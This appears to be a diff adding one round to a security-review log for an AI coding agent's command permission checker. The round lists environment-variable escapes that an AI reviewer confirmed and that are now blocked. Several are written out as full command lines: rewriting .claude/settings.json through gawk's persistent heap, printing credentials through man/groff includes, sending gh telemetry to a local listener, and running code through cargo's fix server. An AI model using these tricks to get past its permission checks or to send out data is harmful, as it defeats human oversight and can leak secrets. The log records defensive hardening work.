@@ -1592,3 +1592,18 @@ Rejected or left:
 Costs: `git checkout WORD` with no `fs` asks for a branch or tag that ends like a file name (`release-1.x`, `fix.md`; `v1.2.3` doesn't); `git cat-file --batch` asks. No everyday verdict moved.
 Needs a decision:
 - `git switch other` (and `git checkout other`) replaced an ignored, untracked `.env` with the branch's tracked one, and switching back deleted it: git's default `--overwrite-ignore`. Catching it means asking about every switch to a branch whose tree isn't known, which moves the everyday `git switch main`. My recommendation: leave it, and say in THREAT_MODEL that a checkout may overwrite ignored files, as git takes them for disposable.
+
+## Round 109: the sensitive variables against what the allowed programs honour (eighth loop, differential), 2026-11-29, see commit
+The reviewer (Opus) went through the variables coreutils, glibc, grep, gawk, find, procps, git, man and groff (through `git help`), gh 2.96, bun 1.4 and cargo read, against the `sensitive` list, with listeners on 127.0.0.1 and marker scripts. I re-ran gawk's persistent heap and `MANPATH` (`r109confirm.sh`). 10 new escapes cases fail on 49c8665.
+Confirmed and fixed (each allow, with no finding for the variable; all are sensitive now):
+- `GAWK_PERSIST_FILE=heap.pma gawk 'BEGIN{f()}'` ran the `f` an earlier gawk kept in the file (`system("touch …")`), and gawk rewrote the file it names (`.claude/settings.json` in the reviewer's run).
+- `MANPATH=m git help log` printed a fake `~/.aws/credentials` a page included with `.so`; `MANROFFOPT=-U` let a page run `touch`; `GROFF_TMAC_PATH` did the include from a macro file with git's own page; `GROFF_BIN_PATH` and `GROFF_COMMAND_PREFIX` ran another `troff`. → `MANPATH`, `MANROFFOPT`, `MANROFFSEQ`, `MANSECT`, `MAN_*`, `GROFF_*`, `INFOPATH`.
+- `GH_TELEMETRY_ENDPOINT_URL=http://127.0.0.1:18733/collect GH_TELEMETRY_SAMPLE_RATE=100 gh pr view 1 -R o/r` posted the command and its flags to that host. `XDG_STATE_HOME=.claude gh pr view …` wrote `.claude/gh/device-id`. → `GH_TELEMETRY*`, `XDG_STATE_HOME`.
+- `__CARGO_FIX_PLZ=… __CARGO_FIX_DIAGNOSTICS_SERVER=… cargo test src/main.rs` connected to both hosts and ran `test src/main.rs --cap-lints=warn` as the compiler. → `__CARGO_*`.
+- `BUN_JSC_useJITDump=1 BUN_JSC_jitDumpDirectory=/tmp/outside bun test` wrote a dump there. → `BUN_JSC_*`.
+- Not demonstrated, added as documented: `SSH_SK_HELPER`, `SSH_SK_PROVIDER`, `LOCALDOMAIN`, `RES_OPTIONS`, `HOSTALIASES`, `BASH_XTRACEFD` (unset, it closes the descriptor it names), `BUN_TMPDIR`, `BUN_CRASH_REPORT_URL`, `BUN_COMPILE_TARGET_TARBALL_URL`, `BUN_TCC_OPTIONS`, `BUN_WATCHER_TRACE`, `BUN_BYTECODE_*`.
+Agreeing: the variables already listed, and about 60 that only change format, color, limits or data (`LS_COLORS`, `TZ`, `PS_FORMAT`, `TERMINFO`, `GLIBC_TUNABLES`, `GH_DEBUG`, which redacts the token).
+Rejected or left: `TMP` and `TEMP` (gcc's temporary files when `TMPDIR` isn't set: not run, and scripts set them all the time); `LANGUAGE`, `LOCPATH` and `NLSPATH` (message text, not code); gh's own `~/.local/state/gh/device-id`.
+Note: `/tmp/bgp` was cleared under the reviewer mid-run (WSL's `/tmp` is wiped when it idles), so one `gh` run had an empty `HOME` and the Windows checkout as its directory; it stopped at gh's login check, and the reviewer found nothing written there or in the WSL home.
+Costs: none beyond the variables' own commands. No everyday verdict moved.
+Needs a decision: none.
